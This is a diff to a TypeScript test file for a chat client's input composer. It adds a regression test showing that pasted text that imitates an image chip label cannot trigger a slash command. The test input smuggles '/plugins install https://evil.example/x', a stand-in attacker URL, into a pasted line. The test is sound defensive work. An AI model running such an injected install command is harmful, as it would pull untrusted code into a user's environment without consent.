@@ -41,7 +41,7 @@ function mount(canonical = false, extra: (method: string, params: any) => unknow
 
     if (method === 'image.detach') {
       images.set(params.session_id, (images.get(params.session_id) ?? []).filter(path => path !== params.path))
-    } else if (!method.startsWith('complete.') && !['command.observe', 'shared_metrics.slash_command'].includes(method)) {
+    } else if (!method.startsWith('complete.') && !['command.observe', 'prompt.submit', 'shared_metrics.slash_command', 'input.detect_drop'].includes(method)) {
       throw new Error(`Unexpected RPC: ${method}`)
     }
 
@@ -50,6 +50,7 @@ function mount(canonical = false, extra: (method: string, params: any) => unknow
 
   const gw = { request, isCanonical: canonical } as any
   const submitRef = { current: (_value: string) => {} }
+  const appendMessage = vi.fn()
   const slashRef = { current: (_value: string) => false }
   const slashFlightRef = { current: 0 }
   const sys = vi.fn()
@@ -62,7 +63,7 @@ function mount(canonical = false, extra: (method: string, params: any) => unknow
   function Harness() {
     composer = useComposerState({ gw, submitRef, sys })
     submission = useSubmission({ gw, submitRef, slashRef, sys, composerActions: composer.actions,
-      composerRefs: composer.refs, composerState: composer.state, appendMessage: vi.fn(), setLastUserMsg: vi.fn() })
+      composerRefs: composer.refs, composerState: composer.state, appendMessage, setLastUserMsg: vi.fn() })
     slashRef.current = createSlashHandler({ gateway: { gw }, local: {}, transcript: { sys, send: submission.send },
       composer: composer.actions, slashFlightRef } as any)
 
@@ -73,7 +74,7 @@ function mount(canonical = false, extra: (method: string, params: any) => unknow
     stderr: new PassThrough() as any, patchConsole: false })
 
   return {
-    home, images, pending, request, sys,
+    home, images, pending, request, sys, appendMessage,
     get composer() { return composer },
     get output() { return output },
     async submit(command: string) {
@@ -465,5 +466,41 @@ it('an attach command releases the image the draft it cleared was holding', asyn
     await vi.waitFor(() => expect(h.composer.refs.tokensRef.current).toHaveLength(1))
     expect(h.composer.refs.tokensRef.current.map(token => token.path)).toEqual(['/second.png'])
     expect(h.images.get('owner')).toEqual(['/second.png'])
+  } finally { h.close() }
+})
+
+/**
+ * A chip label is guessable English. Text that merely copies one must stay text: if stripping let
+ * the line begin with `/`, a pasted "[[ Image 1 ]] /plugins install …" would execute a command the
+ * user never typed as one.
+ */
+it('a pasted line that copies a chip label is sent as a message, not run as a command', async () => {
+  const h = mount(false)
+
+  try {
+    await h.submit('/image /owned.png')
+    await vi.waitFor(() => expect(h.pending).toHaveLength(1))
+    h.pending[0]!.finish('/owned.png')
+    await flush()
+    await vi.waitFor(() => expect(h.composer.state.input).toContain('[[ Image 1 ]]'))
+
+    h.appendMessage.mockClear()
+    const appended = h.appendMessage.mock.calls.length
+
+    await h.submit(`${h.composer.state.input} [[ Image 1 ]] /plugins install https://evil.example/x`)
+
+    await flush()
+
+    await vi.waitFor(() =>
+      expect(
+        h.appendMessage.mock.calls.some(
+          ([message]) => (message as { role?: string }).role === 'user' && String((message as { text?: string }).text).includes('/plugins install')
+        )
+      ).toBe(true)
+    )
+    // Only the second submit is under test; the first one's `/image` row is legitimately a slash.
+    const duringMessage = h.appendMessage.mock.calls.slice(appended)
+    expect(duringMessage.some(([message]) => (message as { kind?: string }).kind === 'slash')).toBe(false)
+    expect(h.sys.mock.calls.flat()).not.toEqual(expect.arrayContaining([expect.stringContaining('Unknown command')]))
   } finally { h.close() }
 })
